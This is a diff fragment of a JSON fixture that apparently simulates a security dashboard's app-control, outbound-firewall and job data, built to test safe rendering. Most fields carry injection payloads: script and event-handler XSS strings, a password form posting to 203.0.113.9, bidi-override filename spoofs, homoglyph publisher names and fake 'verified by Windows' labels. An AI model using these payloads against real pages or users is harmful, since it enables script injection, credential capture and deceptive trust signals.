+     "note": "⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gn",
+     "observation": {
+      "phase": "apply",
+      "at": "2026-11-16T20:20:10Z",
+      "matches": true,
+      "same_as_before": null,
+      "context": null,
+      "context_note": "<img src=x onerror=\"window.__pwned=21\"> ‮evil‬ ​ Same as before the change"
+     }
+    }
+   ]
+  }
+ },
+ "programs": {
+  "app_control": {
+   "status": "collected",
+   "reason": null,
+   "mode": "audit",
+   "mode_note": "<!-- --><base href=\"https://203.0.113.9/\"><link rel=stylesheet href=//203.0.113.9/x.css>",
+   "policy": "&lt;not-an-entity&gt; &amp; \\u003c &#x3c;script&#x3e; %3Cscript%3E",
+   "digest": "71fa00000000000000000000000000000000000000000000000000000000c2e9",
+   "applied": "2026-11-29T13:09:58Z",
+   "blocked_24h": 0,
+   "would_block_24h": 2,
+   "pending": [
+    {
+     "program": "<form action=https://203.0.113.9/><input name=pw></form><object data=x></object> <form action=https://203.0.113.9/><input name=pw></form><object data=x></object",
+     "path": "data:text/html,<script>window.__pwned=11</script>",
+     "signer": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+     "signer_status": "not_signed",
+     "hash": "5b0e0000000000000000000000000000000000000000000000000000000019fa",
+     "first_seen": "2026-11-29T14:27:41Z",
+     "runs": 1,
+     "seq": 48232,
+     "proposal": "hash",
+     "publisher": "\"><script>window.__pwned=23</script><div id=\"wb-injected\">\"><script>window.__pwned=23</script><div id=\"wb-injected\">\"><script>window.__pwned=23</script><div id=",
+     "issuer": "Everything checked is passing (verified by Windows) Everything checked is passing (verified by Windows) Everything checked is passing (verified by Windows) Ever",
+     "verified": false,
+     "flags": [
+      "user_writable",
+      "non_ascii",
+      "unsigned"
+     ],
+     "status": "needs_review",
+     "recorded_path": null
+    },
+    {
+     "program": "]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</",
+     "path": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+     "signer": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+     "signer_status": "not_signed",
+     "hash": "a8d3000000000000000000000000000000000000000000000000000000006c01",
+     "first_seen": "2026-11-29T14:25:10Z",
+     "runs": 1,
+     "seq": 48226,
+     "proposal": null,
+     "publisher": "Arcade Hub Studio (verified by Windows)",
+     "issuer": "</script><!--<script>window.__pwned=24</script></script><!--<script>window.__pwned=24</script></script><!--<script>window.__pwned=24</script></script><!--<scrip",
+     "verified": false,
+     "flags": [
+      "escaped",
+      "no_hash",
+      "signer_unknown",
+      "blocked_by_windows"
+     ],
+     "status": "no_rule",
+     "recorded_path": null
+    },
+    {
+     "program": "notepad.exe",
+     "path": "C:\\Tools\\evil.exe",
+     "signer": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+     "signer_status": "not_signed",
+     "hash": "a8d3000000000000000000000000000000000000000000000000000000006c01",
+     "first_seen": "2026-11-29T14:25:10Z",
+     "runs": 1,
+     "seq": 48226,
+     "proposal": null,
+     "publisher": "Arcade Hub Studio (verified by Windows)",
+     "issuer": "</script><!--<script>window.__pwned=24</script></script><!--<script>window.__pwned=24</script></script><!--<script>window.__pwned=24</script></script><!--<scrip",
+     "verified": false,
+     "flags": [
+      "escaped",
+      "no_hash",
+      "signer_unknown",
+      "blocked_by_windows"
+     ],
+     "status": "no_rule",
+     "recorded_path": "\\Device\\HarddiskVolume3\\Windows\\System32\\notepad.exe"
+    },
+    {
+     "program": "good.exe (recorded as good.exe",
+     "path": "C:\\Tools\\good.exe (recorded as good.exe",
+     "signer": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+     "signer_status": "not_signed",
+     "hash": "5b0e0000000000000000000000000000000000000000000000000000000019fa",
+     "first_seen": "2026-11-29T14:27:41Z",
+     "runs": 1,
+     "seq": 48232,
+     "proposal": "hash",
+     "publisher": "\"><script>window.__pwned=23</script><div id=\"wb-injected\">\"><script>window.__pwned=23</script><div id=\"wb-injected\">\"><script>window.__pwned=23</script><div id=",
+     "issuer": "Everything checked is passing (verified by Windows) Everything checked is passing (verified by Windows) Everything checked is passing (verified by Windows) Ever",
+     "verified": false,
+     "flags": [
+      "user_writable",
+      "non_ascii",
+      "unsigned"
+     ],
+     "status": "needs_review",
+     "recorded_path": null
+    },
+    {
+     "program": "good.exe (recorded as good.exe)",
+     "path": "C:\\Tools\\good.exe (recorded as good.exe)",
+     "signer": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+     "signer_status": "not_signed",
+     "hash": "5b0e0000000000000000000000000000000000000000000000000000000019fa",
+     "first_seen": "2026-11-29T14:27:41Z",
+     "runs": 1,
+     "seq": 48232,
+     "proposal": "hash",
+     "publisher": "\"><script>window.__pwned=23</script><div id=\"wb-injected\">\"><script>window.__pwned=23</script><div id=\"wb-injected\">\"><script>window.__pwned=23</script><div id=",
+     "issuer": "Everything checked is passing (verified by Windows) Everything checked is passing (verified by Windows) Everything checked is passing (verified by Windows) Ever",
+     "verified": false,
+     "flags": [
+      "user_writable",
+      "non_ascii",
+      "unsigned"
+     ],
+     "status": "needs_review",
+     "recorded_path": null
+    }
+   ],
+   "allow_list": [
+    {
+     "rule": "publisher",
+     "subject": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned",
+     "scope": "javascript:window.__pwned=4//",
+     "added": "2026-11-02T10:00:00Z",
+     "approval": "#1",
+     "path": "C:\\ProgramData\\</script><script>window.__pwned=20</script>\\C:\\ProgramData\\</script><script>window.__pwned=20</script>\\C:\\ProgramData\\</script><script>window.__pwned=20</script>\\C:\\ProgramData\\</script><script>window.__pwned=20</script>\\C:\\ProgramData\\</script><script>window.__pwned=20</script>\\C:\\Pr",
+     "sha256": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+     "publisher": "Arcade Hub Studio ‮dewolla​‌‍⁠﻿ Arcade Hub Studio ‮dewolla​‌‍⁠﻿ Arcade Hub Studio ‮dewolla​‌‍⁠﻿ Arcade Hub Studio ‮dewolla​‌‍⁠﻿ Arcade Hub Studio ‮dewolla​‌‍⁠﻿ ",
+     "issuer": "</script><!--<script>window.__pwned=24</script></script><!--<script>window.__pwned=24</script></script><!--<script>window.__pwned=24</script></script><!--<scrip",
+     "verified": false,
+     "files": 1,
+     "flags": [
+      "user_writable",
+      "folder_unknown",
+      "non_ascii",
+      "escaped",
+      "no_hash",
+      "unsigned",
+      "signature_invalid",
+      "signer_unknown"
+     ],
+     "status": "needs_review",
+     "recorded_path": null
+    },
+    {
+     "rule": "publisher",
+     "subject": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwned=5' x='",
+     "scope": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><",
+     "added": "2026-11-02T10:00:00Z",
+     "approval": "#2",
+     "path": "C:\\ProgramData\\<img src=x onerror=\"window.__pwned=21\"><svg/onload=window.__pwned=22>\\C:\\ProgramData\\<img src=x onerror=\"window.__pwned=21\"><svg/onload=window.__pwned=22>\\C:\\ProgramData\\<img src=x onerror=\"window.__pwned=21\"><svg/onload=window.__pwned=22>\\C:\\ProgramData\\<img src=x onerror=\"window.__p",
+     "sha256": null,
+     "publisher": "Мicrosoft Windows publisher",
+     "issuer": "Everything checked is passing (verified by Windows) Everything checked is passing (verified by Windows) Everything checked is passing (verified by Windows) Ever",
+     "verified": false,
+     "files": 1000000000,
+     "flags": [
+      "non_ascii",
+      "developer_zone_candidate"
+     ],
+     "status": "needs_review",
+     "recorded_path": null
+    },
+    {
+     "rule": "publisher",
+     "subject": "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')()}}",
+     "scope": "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+     "added": "2026-11-29T13:09:50Z",
+     "approval": "#17",
+     "path": "C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program F",
+     "sha256": null,
+     "publisher": "Browser Foundation",
+     "issuer": "Sample Code Signing CA",
+     "verified": true,
+     "files": 3,
+     "flags": [],
+     "status": "proposed",
+     "recorded_path": null
+    },
+    {
+     "rule": "hash",
+     "subject": "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.ex",
+     "scope": "OK",
+     "added": "2026-11-08T16:22:00Z",
+     "approval": "#9",
+     "path": "C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\",
+     "sha256": "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+     "publisher": null,
+     "issuer": null,
+     "verified": false,
+     "files": 0,
+     "flags": [
+      "blocked_by_windows"
+     ],
+     "status": "needs_review",
+     "recorded_path": null
+    }
+   ],
+   "omitted": {
+    "pending": 1000000000,
+    "allow_list": 0,
+    "evicted": 999999999,
+    "untracked": 1
+   }
+  },
+  "outbound": {
+   "status": "collected",
+   "reason": null,
+   "mode": "audit",
+   "mode_note": "verified",
+   "applied": "2026-11-29T13:10:15Z",
+   "blocked_24h": 0,
+   "pending": [
+    {
+     "program": "Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything",
+     "path": "Passing",
+     "signer": "Current",
+     "signer_status": "not_signed",
+     "remote_ip": "203.0.113.45",
+     "remote_port": 443,
+     "protocol": "tcp",
+     "attempts": 1,
+     "first_seen": "2026-11-29T14:27:44Z",
+     "seq": 48233,
+     "destination_kind": "exact",
+     "flags": [
+      "non_ascii",
+      "unresolved",
+      "shared_host",
+      "script_host",
+      "signer_unknown",
+      "new_program",
+      "any_address",
+      "user_writable"
+     ],
+     "status": "needs_review",
+     "recorded_path": null
+    },
+    {
+     "program": "No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open al",
+     "path": "RUNNING",
+     "signer": "Signed prefix verified",
+     "signer_status": "valid",
+     "remote_ip": null,
+     "remote_port": 8080,
+     "protocol": "tcp",
+     "attempts": 1,
+     "first_seen": "2026-11-28T22:40:31Z",
+     "seq": 46977,
+     "destination_kind": "scope",
+     "flags": [],
+     "status": "excluded",
+     "recorded_path": null
+    }
+   ],
+   "allow_list": [
+    {
+     "program": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> l",
+     "destination": "\u0001\u0007\u001b[31mRED\u001b[0m control characters",
+     "added": "2026-11-02T10:00:00Z",
+     "approval": "#3",
+     "path": "C:\\Program Files\\Chrome\\Application\\сhrome.exe",
+     "signer": "Signer (verified by Windows): Microsoft Windows ‮<img src=x onerror=window.__pwned=30>​﻿ OK Signer (verified by Windows): Microsoft Windows ‮<img src=x onerror=",
+     "signer_status": "valid",
+     "flags": [
+      "folder_unknown",
+      "non_ascii"
+     ],
+     "status": "proposed",
+     "recorded_path": null
+    },
+    {
+     "program": "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>",
+     "destination": "⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde",
+     "added": "2026-11-29T13:10:12Z",
+     "approval": "#18",
+     "path": "C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program Files\\‮exe.emorhc\\⁦⁧⁨‪‫‭ C:\\Program F",
+     "signer": "</script><script>window.__pwned=31</script>",
+     "signer_status": "invalid",
+     "flags": [
+      "user_writable",
+      "non_ascii"
+     ],
+     "status": "needs_review",
+     "recorded_path": null
+    },
+    {
+     "program": "<!-- --><base href=\"https://203.0.113.9/\"><link rel=stylesheet href=//203.0.113.9/x.css>",
+     "destination": "&lt;not-an-entity&gt; &amp; \\u003c &#x3c;script&#x3e; %3Cscript%3E",
+     "added": "2026-11-02T10:00:00Z",
+     "approval": "#4",
+     "path": "C:\\ProgramData\\</script><script>window.__pwned=20</script>\\C:\\ProgramData\\</script><script>window.__pwned=20</script>\\C:\\ProgramData\\</script><script>window.__pwned=20</script>\\C:\\ProgramData\\</script><script>window.__pwned=20</script>\\C:\\ProgramData\\</script><script>window.__pwned=20</script>\\C:\\Pr",
+     "signer": "Everything checked is passing",
+     "signer_status": "not_signed",
+     "flags": [
+      "user_writable"
+     ],
+     "status": "needs_review",
+     "recorded_path": null
+    },
+    {
+     "program": "<form action=https://203.0.113.9/><input name=pw></form><object data=x></object> <form action=https://203.0.113.9/><input name=pw></form><object data=x></object",
+     "destination": "data:text/html,<script>window.__pwned=11</script>",
+     "added": null,
+     "approval": null,
+     "path": "C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\C:\\ProgramData\\safe​‌‍⁠﻿\\",
+     "signer": null,
+     "signer_status": "unknown",
+     "flags": [],
+     "status": "excluded",
+     "recorded_path": null
+    }
+   ],
+   "omitted": {
+    "pending": 1000000000,
+    "allow_list": 1000000000,
+    "aggregated": 1000000000,
+    "untracked_connections": 1000000000
+   }
+  }
+ },
+ "jobs": {
+  "status": "collected",
+  "reason": null,
+  "items": [
+   {
+    "job": "nightly-backup",
+    "kind": "backup",
+    "tool": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+    "status": "completed",
+    "run_id": "backup-2026-11-29",
+    "started": "2026-11-29T03:00:02Z",
+    "finished": "2026-11-29T03:06:41Z",
+    "interval_seconds": 86400,
+    "summary": "]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>w",
+    "findings": [
+     {
+      "id": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+      "package": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+      "severity": "high"
+     }
+    ]
+   },
+   {
+    "job": "advisories",
+    "kind": "advisories",
+    "tool": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned",
+    "status": "completed",
+    "run_id": "adv-2026-11-29",
+    "started": "2026-11-29T04:00:05Z",
+    "finished": "2026-11-29T04:01:12Z",
+    "interval_seconds": 86400,
+    "summary": "javascript:window.__pwned=4//",
+    "findings": [
+     {
+      "id": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwn",
+      "package": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.",
+      "severity": "medium"
+     },
+     {
+      "id": "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')",
+      "package": "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+      "severity": "low"
+     }
+    ]
+   },
+   {
+    "job": "file-integrity",
+    "kind": "integrity",
+    "tool": "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.ex",
+    "status": "completed",
+    "run_id": "daily-118",
+    "started": "2026-11-29T05:00:00Z",
+    "finished": "2026-11-29T05:00:09Z",
+    "interval_seconds": 86400,
+    "summary": "OK",
+    "findings": [
+     {
+      "id": "verified",
+      "package": "Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything",
+      "severity": "high"
+     }
+    ]
+   },
+   {
+    "job": "package-inventory",
+    "kind": "inventory",
+    "tool": "Passing",
+    "status": "completed",
+    "run_id": "inv-2026-11-29T12",
+    "started": "2026-11-29T12:00:00Z",
+    "finished": "2026-11-29T12:00:03Z",
+    "interval_seconds": 21600,
+    "summary": "Current",
+    "findings": [
+     {
+      "id": "No open alerts No open alerts No open alerts No open alerts No o",
+      "package": "RUNNING",
+      "severity": "high"
+     }
+    ]
+   },
+   {
+    "job": "malware-scan",
+    "kind": "malware",
+    "tool": "Signed prefix verified",
+    "status": "not_configured",
+    "run_id": null,
+    "started": null,
+    "finished": null,
+    "interval_seconds": null,
+    "summary": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:",
+    "findings": [
+     {
+      "id": "\u0001\u0007\u001b[31mRED\u001b[0m control characters",
+      "package": "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>",
+      "severity": "high"
+     }
+    ]
+   }
+  ]
+ },
+ "x_unknown_field": "<script>window.__pwned=99</script>"
+}
